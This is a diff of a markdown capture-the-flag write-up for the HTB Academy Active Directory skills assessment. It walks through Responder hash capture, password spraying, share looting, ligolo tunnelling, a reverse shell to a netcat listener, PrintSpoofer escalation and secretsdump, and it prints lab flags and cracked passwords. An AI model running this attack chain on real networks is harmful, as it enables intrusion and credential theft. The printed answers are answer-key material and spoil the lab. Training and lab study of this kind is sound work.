 ![Figure 100.3 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p100_03.jpg)
-*_Figure 100.3 — Lab execution and output verification (Page 100)_*
+*Figure 100.3 — Lab execution and output verification (Page 100)*
 
 ![Figure 100.4 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p100_04.jpg)
-*_Figure 100.4 — Lab execution and output verification (Page 100)_*
+*Figure 100.4 — Lab execution and output verification (Page 100)*
 
 ![Figure 100.5 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p100_05.jpg)
-*_Figure 100.5 — Lab execution and output verification (Page 100)_*
+*Figure 100.5 — Lab execution and output verification (Page 100)*
 
 
 ### Capstone: Skills Assessment
@@ -3063,7 +3219,7 @@ flag.txt':
 
 First, we will ssh-login to the Linux machine 'ACADEMY-EA-PAR01-
 SA2'.
-First – lets determine what are the active hosts on the Active Directory
+First – let's determine what are the active hosts on the Active Directory
 network, first, we will determine the network's address with the command
 route -n
 
@@ -3071,22 +3227,25 @@ route -n
 The network address is '172.16.6.0', the interface name is 'ens224' and the
 subnet mask is 23 (deduced from 'Genmask).
 We will also determine our own IP within the said network with the command:
+
+```bash
 ifconfig ens224
+```
 
 
-Now – lets run network scan with the tool 'fping' (full details about the tool are
+Now – let's run network scan with the tool 'fping' (full details about the tool are
 detailed in the section 'Initial Enumeration of the Domain') – we will use the
 command:
 fping -asgq 172.16.6.0/23 > alive_hosts.txt
 
 ![Figure 101.1 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p101_01.jpg)
-*_Figure 101.1 — Lab execution and output verification (Page 101)_*
+*Figure 101.1 — Lab execution and output verification (Page 101)*
 
 ![Figure 101.2 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p101_02.jpg)
-*_Figure 101.2 — Lab execution and output verification (Page 101)_*
+*Figure 101.2 — Lab execution and output verification (Page 101)*
 
 
-We have 4 alive hosts – lets cat the output file to observe them:
+We have 4 alive hosts – let's cat the output file to observe them:
 ```bash
 cat alive_hosts.txt
 ```
@@ -3099,18 +3258,17 @@ those devices.
 We will run the tool 'Responder' on the interface with the intention of
 capturing NTLM hashes from the users (the same method that were used on
 the section 'LLMNR/NBT-NS Poisoning - from Linux' from the category 'Sniffing
-out a Foothold', where the method is extensively detailed) – the command to
+out a Foothold', where the method is extensively detailed) – the command to run the responder is:
 ```bash
-run the responder is:
 sudo responder -I ens224
 ```
 where 'ens224' is our target interface:
 
 ![Figure 102.1 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p102_01.jpg)
-*_Figure 102.1 — Lab execution and output verification (Page 102)_*
+*Figure 102.1 — Lab execution and output verification (Page 102)*
 
 ![Figure 102.2 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p102_02.jpg)
-*_Figure 102.2 — Lab execution and output verification (Page 102)_*
+*Figure 102.2 — Lab execution and output verification (Page 102)*
 
 
 And after several moments of listening we will get this:
@@ -3131,16 +3289,16 @@ Confirming 'AB920' is the user in which we can gain foothold within the target
 Active Directory.
 
 ![Figure 103.1 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p103_01.jpg)
-*_Figure 103.1 — Lab execution and output verification (Page 103)_*
+*Figure 103.1 — Lab execution and output verification (Page 103)*
 
 ![Figure 103.2 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p103_02.png)
-*_Figure 103.2 — Lab execution and output verification (Page 103)_*
+*Figure 103.2 — Lab execution and output verification (Page 103)*
 
 ![Figure 103.3 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p103_03.jpg)
-*_Figure 103.3 — Lab execution and output verification (Page 103)_*
+*Figure 103.3 — Lab execution and output verification (Page 103)*
 
 ![Figure 103.4 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p103_04.jpg)
-*_Figure 103.4 — Lab execution and output verification (Page 103)_*
+*Figure 103.4 — Lab execution and output verification (Page 103)*
 
 
 > **Lab Question (Page 104)**: What is this user's cleartext password?
@@ -3159,9 +3317,14 @@ hashcat -m 5600 ab920.txt rockyou.txt
 ```
 
 
-Question: Submit the contents of the C:\flag.txt file on MS01.
-Answer: aud1t_gr0up_m3mbersh1ps!
-Method: First, lets look for MS01 IP with nslookup:
+> **Lab Question**: Submit the contents of the C:\flag.txt file on MS01.
+>
+> **Flag / Answer**: `aud1t_gr0up_m3mbersh1ps!`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+First, let's look for MS01 IP with nslookup:
 ```bash
 nslookup MS01.INLANEFREIGHT.LOCAL 172.16.7.3
 ```
@@ -3177,10 +3340,10 @@ scanning the first 7500 ports of the machine with detailed information about
 the services (-sV).
 
 ![Figure 104.1 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p104_01.jpg)
-*_Figure 104.1 — Lab execution and output verification (Page 104)_*
+*Figure 104.1 — Lab execution and output verification (Page 104)*
 
 ![Figure 104.2 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p104_02.jpg)
-*_Figure 104.2 — Lab execution and output verification (Page 104)_*
+*Figure 104.2 — Lab execution and output verification (Page 104)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3191,10 +3354,10 @@ blocked for external connection requests (same with the rpc) and will not
 accept connection.  A workaround has to be found.
 
 ![Figure 105.1 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p105_01.jpg)
-*_Figure 105.1 — Lab execution and output verification (Page 105)_*
+*Figure 105.1 — Lab execution and output verification (Page 105)*
 
 ![Figure 105.2 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p105_02.jpg)
-*_Figure 105.2 — Lab execution and output verification (Page 105)_*
+*Figure 105.2 — Lab execution and output verification (Page 105)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3205,7 +3368,7 @@ evil-winrm -i 172.16.7.50 -u AB920 -p weasal
 where '-i' is the target IP address of MS01, '-u' is the username and '-p' is the
 password:
 
-We are presented with a shell to MS01! Lets run the command:
+We are presented with a shell to MS01! Let's run the command:
 ```bash
 cat C:\flag.txt
 ```
@@ -3223,10 +3386,10 @@ ens192), and the MS01 Windows machine, which belongs to the Active
 Directory network with the IP '172.16.7.50'.
 
 ![Figure 106.1 — Lab execution and output verification (Page 106)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p106_01.jpg)
-*_Figure 106.1 — Lab execution and output verification (Page 106)_*
+*Figure 106.1 — Lab execution and output verification (Page 106)*
 
 ![Figure 106.2 — Lab execution and output verification (Page 106)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p106_02.jpg)
-*_Figure 106.2 — Lab execution and output verification (Page 106)_*
+*Figure 106.2 — Lab execution and output verification (Page 106)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3243,13 +3406,13 @@ machine. We will use the same python server technique used in 'Skill
 Assessment I':
 
 ![Figure 107.1 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p107_01.jpg)
-*_Figure 107.1 — Lab execution and output verification (Page 107)_*
+*Figure 107.1 — Lab execution and output verification (Page 107)*
 
 ![Figure 107.2 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p107_02.jpg)
-*_Figure 107.2 — Lab execution and output verification (Page 107)_*
+*Figure 107.2 — Lab execution and output verification (Page 107)*
 
 ![Figure 107.3 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p107_03.jpg)
-*_Figure 107.3 — Lab execution and output verification (Page 107)_*
+*Figure 107.3 — Lab execution and output verification (Page 107)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3264,7 +3427,7 @@ using 'wget' command (the download will take a minute or 2):
 *Pay attention that for the pwnbox the user is 'htb-ac-1099135@htb-zztdfxnkfi'
 And for the Linux target PAR01-SA2 machine the user is 'htb-student@skills-
 par01', to differentiate between the terminals. *
-Lets confirm transfer to PAR01-SA2:
+Let's confirm transfer to PAR01-SA2:
 
 We run the same extraction command on the agent
 ```bash
@@ -3276,16 +3439,16 @@ Ok good, at this point we have the proxy ready on pwnbox attacking machine,
 and the agent ready on PAR01-SA2 target machine.
 
 ![Figure 108.1 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p108_01.jpg)
-*_Figure 108.1 — Lab execution and output verification (Page 108)_*
+*Figure 108.1 — Lab execution and output verification (Page 108)*
 
 ![Figure 108.2 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p108_02.jpg)
-*_Figure 108.2 — Lab execution and output verification (Page 108)_*
+*Figure 108.2 — Lab execution and output verification (Page 108)*
 
 ![Figure 108.3 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p108_03.jpg)
-*_Figure 108.3 — Lab execution and output verification (Page 108)_*
+*Figure 108.3 — Lab execution and output verification (Page 108)*
 
 ![Figure 108.4 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p108_04.jpg)
-*_Figure 108.4 — Lab execution and output verification (Page 108)_*
+*Figure 108.4 — Lab execution and output verification (Page 108)*
 
 
 Next, we will run the same linking sequence of commands on the pwnbox we
@@ -3298,16 +3461,22 @@ sudo ip route add 172.16.6.0/23 dev ligolo
 where 'htb-ac-1099135' is the pwnbox user.
 
 And when ready – we run the proxy:
+
+```bash
 ./proxy -selfcert
+```
 
 
 The proxy is Listening on default port 11601
 While the proxy is listening on the pwnbox, we run the agent on PAR01-SA2:
-./agent -connect 10.10.15.166:11601 -ignore-cert
-When the agent has executed on the target PAR02-SA2, on the pwnbox proxy
-we will get agent joined.
+
 ```bash
-Run on the proxy CLI the commands:
+./agent -connect 10.10.15.166:11601 -ignore-cert
+```
+
+When the agent has executed on the target PAR02-SA2, on the pwnbox proxy
+we will get agent joined. Run on the proxy CLI the commands:
+```bash
 session
 ```
 1
@@ -3315,17 +3484,17 @@ start
 to select session 1 (our agent that just joined), and start the tunnelling:
 
 ![Figure 109.1 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p109_01.jpg)
-*_Figure 109.1 — Lab execution and output verification (Page 109)_*
+*Figure 109.1 — Lab execution and output verification (Page 109)*
 
 ![Figure 109.2 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p109_02.jpg)
-*_Figure 109.2 — Lab execution and output verification (Page 109)_*
+*Figure 109.2 — Lab execution and output verification (Page 109)*
 
 ![Figure 109.3 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p109_03.jpg)
-*_Figure 109.3 — Lab execution and output verification (Page 109)_*
+*Figure 109.3 — Lab execution and output verification (Page 109)*
 
 
 At this point we should have a connection from pwnbox to MS01
-Lets confirm that via pinging MS01 from pwnbox:
+Let's confirm that via pinging MS01 from pwnbox:
 
 Good! We have a connection – we can RDP our way in to MS01 from the
 pwnbox, using the same xfreerdp command we did throughout the writeup:
@@ -3340,10 +3509,10 @@ And we successfully RDP our way in to MS01:
 Open the C:\ drive:
 
 ![Figure 110.1 — Lab execution and output verification (Page 110)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p110_01.jpg)
-*_Figure 110.1 — Lab execution and output verification (Page 110)_*
+*Figure 110.1 — Lab execution and output verification (Page 110)*
 
 ![Figure 110.2 — Lab execution and output verification (Page 110)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p110_02.jpg)
-*_Figure 110.2 — Lab execution and output verification (Page 110)_*
+*Figure 110.2 — Lab execution and output verification (Page 110)*
 
 
 > **Lab Question (Page 111)**: Use a common method to obtain weak credentials for another user. Submit the username for the user whose credentials you obtain.
@@ -3369,10 +3538,10 @@ also 'enhanced' the 'crackmapexec' command to include user's credentials in
 it:
 
 ![Figure 111.1 — Lab execution and output verification (Page 111)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p111_01.jpg)
-*_Figure 111.1 — Lab execution and output verification (Page 111)_*
+*Figure 111.1 — Lab execution and output verification (Page 111)*
 
 ![Figure 111.2 — Lab execution and output verification (Page 111)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p111_02.jpg)
-*_Figure 111.2 — Lab execution and output verification (Page 111)_*
+*Figure 111.2 — Lab execution and output verification (Page 111)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3389,33 +3558,36 @@ Anyway every line is at a format which contains far more information then we
 need – we need only the usernames themselves.
 In the picture above we can observe that the name of the usernames are
 located at the fifth column, just after the '\'mark.
-Lets Isolate them by truncation technique, we will need 'awk', and 'cut':
+Let's Isolate them by truncation technique, we will need 'awk', and 'cut':
 ```bash
 cat users.txt | awk '{print $5}' | cut -d '\' -f2 >
 final_users.txt
 ```
 
 ![Figure 112.1 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p112_01.png)
-*_Figure 112.1 — Lab execution and output verification (Page 112)_*
+*Figure 112.1 — Lab execution and output verification (Page 112)*
 
 ![Figure 112.2 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p112_02.jpg)
-*_Figure 112.2 — Lab execution and output verification (Page 112)_*
+*Figure 112.2 — Lab execution and output verification (Page 112)*
 
 ![Figure 112.3 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p112_03.png)
-*_Figure 112.3 — Lab execution and output verification (Page 112)_*
+*Figure 112.3 — Lab execution and output verification (Page 112)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```bash
 kerbrute passwordspray -d inlanefreight.local --dc
+```
+
 172.16.7.3 final_users.txt Welcome1
 one success – BR086
 
 ![Figure 113.1 — Lab execution and output verification (Page 113)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p113_01.png)
-*_Figure 113.1 — Lab execution and output verification (Page 113)_*
+*Figure 113.1 — Lab execution and output verification (Page 113)*
 
 ![Figure 113.2 — Lab execution and output verification (Page 113)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p113_02.jpg)
-*_Figure 113.2 — Lab execution and output verification (Page 113)_*
+*Figure 113.2 — Lab execution and output verification (Page 113)*
 
 
 > **Lab Question (Page 114)**: What is this user's password?
@@ -3428,11 +3600,15 @@ one success – BR086
 'Welcome1' is the weak password used for the previous question's
 'kerbture' method.
 
-Question: Locate a configuration file containing an MSSQL connection string.
-What is the password for the user listed in this file?
-Answer: D@ta_bAse_adm1n!
-Method: Method 1: we will use the newly obtained credentials of 'BR086' –
-lets run the following command to determine which shares 'BR086' can read
+> **Lab Question**: Locate a configuration file containing an MSSQL connection string. What is the password for the user listed in this file?
+>
+> **Flag / Answer**: `D@ta_bAse_adm1n!`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Method 1: we will use the newly obtained credentials of 'BR086' –
+let's run the following command to determine which shares 'BR086' can read
 within DC01
 ```bash
 sudo crackmapexec smb 172.16.7.3 -u BR086 -p Welcome1 --
@@ -3448,23 +3624,26 @@ permissions, however I will tell you upfront that some of the files within
 with AB920 will not work – you have to use 'BR086' – or quoting the question's
 hint: 'remember not all users have the same permissions'.
 
-Anyway, now that we have read access to 'Department Shares' – lets download
+Anyway, now that we have read access to 'Department Shares' – let's download
 its content to PAR02-SA2 machine, and read any relevant connectionStrings
 from there – we will use the commands:
+
+```bash
 mkdir imported_data
+```
 
 ![Figure 114.1 — Lab execution and output verification (Page 114)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p114_01.jpg)
-*_Figure 114.1 — Lab execution and output verification (Page 114)_*
+*Figure 114.1 — Lab execution and output verification (Page 114)*
 
 
 ```bash
 sudo mount -t cifs //172.16.7.3/"Department Shares"
 imported_data -o username=BR086,password=Welcome1
 ```
-lets confirm download
+let's confirm download
 
 Now when the data is safely on our machine – on the directory
-'imported_data', lets search it
+'imported_data', let's search it
 ```bash
 sudo find imported_data -type f 2>/dev/null | xargs grep -i
 "connectionString" 2>/dev/null
@@ -3488,13 +3667,13 @@ python3 -m http.server 8080
 ```
 
 ![Figure 115.1 — Lab execution and output verification (Page 115)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p115_01.jpg)
-*_Figure 115.1 — Lab execution and output verification (Page 115)_*
+*Figure 115.1 — Lab execution and output verification (Page 115)*
 
 ![Figure 115.2 — Lab execution and output verification (Page 115)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p115_02.jpg)
-*_Figure 115.2 — Lab execution and output verification (Page 115)_*
+*Figure 115.2 — Lab execution and output verification (Page 115)*
 
 ![Figure 115.3 — Lab execution and output verification (Page 115)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p115_03.jpg)
-*_Figure 115.3 — Lab execution and output verification (Page 115)_*
+*Figure 115.3 — Lab execution and output verification (Page 115)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3510,9 +3689,8 @@ Confirm download:
 
 From 'PAR01-SA2' to MS01:
 ```bash
-python3 -m http.server 8080
+python3 -m http.server 8080 start web server on 'PAR01-SA2':
 ```
-start web server on 'PAR01-SA2':
 
 ```bash
 Use evil-WinRM to quickly have a shell to MS01 and run
@@ -3524,19 +3702,19 @@ Snaffler.exe
 And confirm download on the RDP:
 
 ![Figure 116.1 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p116_01.jpg)
-*_Figure 116.1 — Lab execution and output verification (Page 116)_*
+*Figure 116.1 — Lab execution and output verification (Page 116)*
 
 ![Figure 116.2 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p116_02.jpg)
-*_Figure 116.2 — Lab execution and output verification (Page 116)_*
+*Figure 116.2 — Lab execution and output verification (Page 116)*
 
 ![Figure 116.3 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p116_03.jpg)
-*_Figure 116.3 — Lab execution and output verification (Page 116)_*
+*Figure 116.3 — Lab execution and output verification (Page 116)*
 
 ![Figure 116.4 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p116_04.jpg)
-*_Figure 116.4 — Lab execution and output verification (Page 116)_*
+*Figure 116.4 — Lab execution and output verification (Page 116)*
 
 ![Figure 116.5 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p116_05.jpg)
-*_Figure 116.5 — Lab execution and output verification (Page 116)_*
+*Figure 116.5 — Lab execution and output verification (Page 116)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3555,10 +3733,10 @@ Then on BR920 powershell, run the following command:
 .\Snaffler.exe  -d INLANEFREIGHT.LOCAL -s -v data
 
 ![Figure 117.1 — Lab execution and output verification (Page 117)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p117_01.jpg)
-*_Figure 117.1 — Lab execution and output verification (Page 117)_*
+*Figure 117.1 — Lab execution and output verification (Page 117)*
 
 ![Figure 117.2 — Lab execution and output verification (Page 117)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p117_02.jpg)
-*_Figure 117.2 — Lab execution and output verification (Page 117)_*
+*Figure 117.2 — Lab execution and output verification (Page 117)*
 
 
 > **Lab Question (Page 118)**: Submit the contents of the flag.txt file on the Administrator Desktop on the SQL01 host.
@@ -3570,28 +3748,31 @@ Then on BR920 powershell, run the following command:
 
 First let's determine the IP Address of SQL01:
 ```bash
-nslookup SQL01.INLANEFREIGHT.LOCAL 172.16.7.3
+nslookup SQL01.INLANEFREIGHT.LOCAL 172.16.7.3 the IP(v4) is 172.16.7.60
 ```
-the IP(v4) is 172.16.7.60
 
-Lets try to use the recent obtained credentials to connect to the sql host in the
+Let's try to use the recent obtained credentials to connect to the sql host in the
 same manner used in the SQL question in 'Privileged Access' section:
+
+```bash
 mssqlclient.py INLANEFREIGHT/netdb@172.16.7.60
+```
+
 we are prompted for password:
 
-Upon entering the password get the the SQL CLI. Lets get the flag with the
+Upon entering the password get the the SQL CLI. Let's get the flag with the
 command:
 xp_cmdshell type C:\Users\Administrator\Desktop\flag.txt
 access denied
 
 ![Figure 118.1 — Lab execution and output verification (Page 118)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p118_01.jpg)
-*_Figure 118.1 — Lab execution and output verification (Page 118)_*
+*Figure 118.1 — Lab execution and output verification (Page 118)*
 
 ![Figure 118.2 — Lab execution and output verification (Page 118)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p118_02.jpg)
-*_Figure 118.2 — Lab execution and output verification (Page 118)_*
+*Figure 118.2 — Lab execution and output verification (Page 118)*
 
 ![Figure 118.3 — Lab execution and output verification (Page 118)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p118_03.png)
-*_Figure 118.3 — Lab execution and output verification (Page 118)_*
+*Figure 118.3 — Lab execution and output verification (Page 118)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3608,10 +3789,10 @@ Windows server 2016/2019 but that irrelevant for our current purpose)
 We can download an exploit from here.
 
 ![Figure 119.1 — Lab execution and output verification (Page 119)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p119_01.jpg)
-*_Figure 119.1 — Lab execution and output verification (Page 119)_*
+*Figure 119.1 — Lab execution and output verification (Page 119)*
 
 ![Figure 119.2 — Lab execution and output verification (Page 119)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p119_02.png)
-*_Figure 119.2 — Lab execution and output verification (Page 119)_*
+*Figure 119.2 — Lab execution and output verification (Page 119)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3621,18 +3802,21 @@ unzip printspoofer-master.zip
 ```
 
 
-We need the .exe file within the directory 'printspoofer-master', for convience
+We need the .exe file within the directory 'printspoofer-master', for convenience
 – I moved it to the home directory with the command:
-mv printspoofer-master/PrintSpoofer.exe PrintSpoofer.exe
 
-lets confirm 'PrintSpoofer.exe' existence in 'PAR01-SA2' target machine:
+```bash
+mv printspoofer-master/PrintSpoofer.exe PrintSpoofer.exe
+```
+
+let's confirm 'PrintSpoofer.exe' existence in 'PAR01-SA2' target machine:
 
 
 Ok, so we have the 'PrintSpoofer.exe' in 'PAR01-SA2' target machine, now the
 objective is to transfer the executable to SQL01 machine.
 For that (and the next parts) – we will initiate reverse shell from SQL01
 (172.16.7.60) to PAR01-SA2 (our target machine) (172.16.7.240)
-On PAR01-SA2 lets run a netcat listener on port 4444:
+On PAR01-SA2 let's run a netcat listener on port 4444:
 ```bash
 nc -lnvp 4444
 ```
@@ -3642,10 +3826,10 @@ then we go to revshell generator to create custom reverse shell payload:
 here).
 
 ![Figure 120.1 — Lab execution and output verification (Page 120)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p120_01.jpg)
-*_Figure 120.1 — Lab execution and output verification (Page 120)_*
+*Figure 120.1 — Lab execution and output verification (Page 120)*
 
 ![Figure 120.2 — Lab execution and output verification (Page 120)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p120_02.jpg)
-*_Figure 120.2 — Lab execution and output verification (Page 120)_*
+*Figure 120.2 — Lab execution and output verification (Page 120)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3655,17 +3839,17 @@ as we can see, the copied base64 payload are within quotation marks, that's
 why a we could not direct copy the 'powershell -e' as well:
 
 ![Figure 121.1 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p121_01.jpg)
-*_Figure 121.1 — Lab execution and output verification (Page 121)_*
+*Figure 121.1 — Lab execution and output verification (Page 121)*
 
 ![Figure 121.2 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p121_02.jpg)
-*_Figure 121.2 — Lab execution and output verification (Page 121)_*
+*Figure 121.2 — Lab execution and output verification (Page 121)*
 
 ![Figure 121.3 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p121_03.jpg)
-*_Figure 121.3 — Lab execution and output verification (Page 121)_*
+*Figure 121.3 — Lab execution and output verification (Page 121)*
 
 
 When running the command we have a shell from SQL01 to 'PAR01-SA2'.
-Lets run python http.server on 'PAR01-SA2':
+Let's run python http.server on 'PAR01-SA2':
 
 And on the SQL01 reverse shell terminal, we will a. Move to 'Windows\Temp
 folder', b. Download the exe from 'PAR01-SA2' target machine:
@@ -3687,13 +3871,13 @@ executable, for any other paths it will fail. * the 'ls' command will confirm th
 download:
 
 ![Figure 122.1 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p122_01.jpg)
-*_Figure 122.1 — Lab execution and output verification (Page 122)_*
+*Figure 122.1 — Lab execution and output verification (Page 122)*
 
 ![Figure 122.2 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p122_02.jpg)
-*_Figure 122.2 — Lab execution and output verification (Page 122)_*
+*Figure 122.2 — Lab execution and output verification (Page 122)*
 
 ![Figure 122.3 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p122_03.jpg)
-*_Figure 122.3 — Lab execution and output verification (Page 122)_*
+*Figure 122.3 — Lab execution and output verification (Page 122)*
 
 
 Now – the first thing i've tried is to directly cat the flag with the PrintSpoofer:
@@ -3701,15 +3885,18 @@ Now – the first thing i've tried is to directly cat the flag with the PrintSpo
 C:\Users\Administrators\Desktop\flag.txt"
 Didn't work – no privileges:
 
-So lets try something else – like change the administrator password:
+So let's try something else – like change the administrator password:
 .\PrintSpoofer.exe -i -c "net user administrator jonsnow"
 
 
 It worked! The administrator's password is now 'jonsnow'.
 
-Now lets go to 'PAR01-SA2' terminal, and try to access the SQL01 machine with
+Now let's go to 'PAR01-SA2' terminal, and try to access the SQL01 machine with
 the credentials 'administrator:jonsnow':
+
+```bash
 mssqlclient.py INLANEFREIGHT/administrator@172.16.7.60
+```
 
 
 Logon failed. Maybe we can enter via other service, the nmap scan did show
@@ -3719,13 +3906,13 @@ evil-winrm -i 172.16.7.60 -u administrator -p jonsnow
 ```
 
 ![Figure 123.1 — Lab execution and output verification (Page 123)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p123_01.jpg)
-*_Figure 123.1 — Lab execution and output verification (Page 123)_*
+*Figure 123.1 — Lab execution and output verification (Page 123)*
 
 ![Figure 123.2 — Lab execution and output verification (Page 123)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p123_02.jpg)
-*_Figure 123.2 — Lab execution and output verification (Page 123)_*
+*Figure 123.2 — Lab execution and output verification (Page 123)*
 
 ![Figure 123.3 — Lab execution and output verification (Page 123)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p123_03.jpg)
-*_Figure 123.3 — Lab execution and output verification (Page 123)_*
+*Figure 123.3 — Lab execution and output verification (Page 123)*
 
 
 > **Lab Question (Page 124)**: Submit the contents of the flag.txt file on the Administrator Desktop on the MS01 host.
@@ -3740,13 +3927,16 @@ changed to 'jonsnow', and 'Ligolo' routing is established from pwnbox to active
 directory network) -
 We will use the recent obtained SQL01 admin credentials to dump the hashes,
 we will use the command - option 1:
+
+```bash
 secretsdump.py administrator:jonsnow@172.16.7.60
+```
 
 ![Figure 124.1 — Lab execution and output verification (Page 124)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p124_01.jpg)
-*_Figure 124.1 — Lab execution and output verification (Page 124)_*
+*Figure 124.1 — Lab execution and output verification (Page 124)*
 
 ![Figure 124.2 — Lab execution and output verification (Page 124)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p124_02.jpg)
-*_Figure 124.2 — Lab execution and output verification (Page 124)_*
+*Figure 124.2 — Lab execution and output verification (Page 124)*
 
 
 We can observe the 'mssqlsvc' credentials are clear-text visible.
@@ -3759,21 +3949,20 @@ local-auth --lsa
 
 
 *both commands above do the exact same purpose *
-When we have mssqlsvc: Sup3rS3cur3maY5ql$3rverE credentials – lets run
+When we have mssqlsvc: Sup3rS3cur3maY5ql$3rverE credentials – let's run
 them on MS01 RDP:
 ```bash
-xfreerdp /v:172.16.7.50 /u:mssqlsvc
-/p:'Sup3rS3cur3maY5ql$3rverE' /dynamic-resolution
+xfreerdp /v:172.16.7.50 /u:mssqlsvc /p:'Sup3rS3cur3maY5ql$3rverE' /dynamic-resolution
 ```
 *make sure that the password are within quotation marks because of the '$'
 symbol in it. *
 *we can also use WinRM, but RDP is cooler (: *
 
 ![Figure 125.1 — Lab execution and output verification (Page 125)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p125_01.jpg)
-*_Figure 125.1 — Lab execution and output verification (Page 125)_*
+*Figure 125.1 — Lab execution and output verification (Page 125)*
 
 ![Figure 125.2 — Lab execution and output verification (Page 125)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p125_02.jpg)
-*_Figure 125.2 — Lab execution and output verification (Page 125)_*
+*Figure 125.2 — Lab execution and output verification (Page 125)*
 
 
 > **Lab Question (Page 126)**: Obtain credentials for a user who has GenericAll rights over the Domain Admins group. What's this user's account name?
